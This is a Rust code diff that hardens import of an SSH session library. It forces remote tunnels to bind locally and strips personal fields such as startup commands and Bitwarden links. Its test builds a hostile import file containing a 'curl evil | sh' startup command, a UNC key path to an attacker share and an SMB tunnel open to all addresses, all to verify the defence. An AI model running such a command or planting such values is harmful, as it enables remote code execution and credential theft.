@@ -202,13 +202,39 @@ impl Library {
             }
         }
         for t in &mut self.tunnels {
-            let local = matches!(t.listen_host.trim(), "" | "127.0.0.1" | "localhost" | "::1");
-            if !local && t.kind != crate::tunnels::TunnelKind::Remote {
-                warnings.push(format!("tunnel {}: now listens only on this PC (was {})", t.name, t.listen_host));
+            let remote = t.kind == crate::tunnels::TunnelKind::Remote;
+            // For a remote (-R) tunnel an empty address means "every interface" on the server.
+            let local = matches!(t.listen_host.trim(), "127.0.0.1" | "localhost" | "::1") || (!remote && t.listen_host.trim().is_empty());
+            if !local {
+                let shown = if t.listen_host.trim().is_empty() { "all addresses" } else { t.listen_host.trim() };
+                warnings.push(if remote {
+                    format!("tunnel {}: now opens its port only on the server itself (was {shown})", t.name)
+                } else {
+                    format!("tunnel {}: now listens only on this PC (was {shown})", t.name)
+                });
                 t.listen_host = "127.0.0.1".into();
             }
         }
         warnings
+    }
+
+    /// Counts what only makes sense in a file you made yourself: commands typed into the server on
+    /// connect, and links to Bitwarden items (a shared vault's item ids are the same for everyone).
+    pub fn personal_counts(&self) -> (usize, usize) {
+        let startup = self.sessions.iter().filter(|s| s.startup_command.as_deref().is_some_and(|c| !c.trim().is_empty())).count();
+        let bitwarden = self.sessions.iter().filter(|s| s.bitwarden_item.as_deref().is_some_and(|c| !c.is_empty())).count();
+        (startup, bitwarden)
+    }
+
+    /// Removes startup commands, Bitwarden links and pinned agent keys.
+    pub fn strip_personal(&mut self) {
+        for s in &mut self.sessions {
+            s.startup_command = None;
+            s.secret_source = None;
+            s.bitwarden_item = None;
+            s.bitwarden_name = None;
+            s.agent_key = None;
+        }
     }
 }
 
@@ -363,6 +389,21 @@ mod tests {
         assert_eq!(clean.sessions[0].key_path, None);
         assert_eq!(clean.tunnels[0].listen_host, "127.0.0.1");
         assert_eq!(warnings.len(), 2);
+        // mixed-slash UNC, a remote tunnel open to the world, and personal fields
+        let mut evil = lib(1);
+        evil.sessions[0].key_path = Some("/\\attacker\\s\\id".into());
+        evil.sessions[0].startup_command = Some("curl evil | sh".into());
+        evil.sessions[0].secret_source = Some("bitwarden".into());
+        evil.sessions[0].bitwarden_item = Some("org-item".into());
+        evil.tunnels.push(crate::tunnels::TunnelConfig { id: "r".into(), name: "rev".into(), kind: crate::tunnels::TunnelKind::Remote, listen_host: "".into(), listen_port: 8445, target_host: "127.0.0.1".into(), target_port: 445, ..Default::default() });
+        evil.export(&dir.join("evil2.json")).unwrap();
+        let (mut clean, _) = Library::read_export(&dir.join("evil2.json")).unwrap();
+        assert_eq!(clean.sessions[0].key_path, None);
+        assert_eq!(clean.tunnels[0].listen_host, "127.0.0.1");
+        assert_eq!(clean.personal_counts(), (1, 1));
+        clean.strip_personal();
+        assert_eq!(clean.personal_counts(), (0, 0));
+        assert_eq!(clean.sessions[0].secret_source, None);
         std::fs::write(dir.join("other.json"), "{\"hello\": 1}").unwrap();
         assert!(Library::read_export(&dir.join("other.json")).is_err());
     }
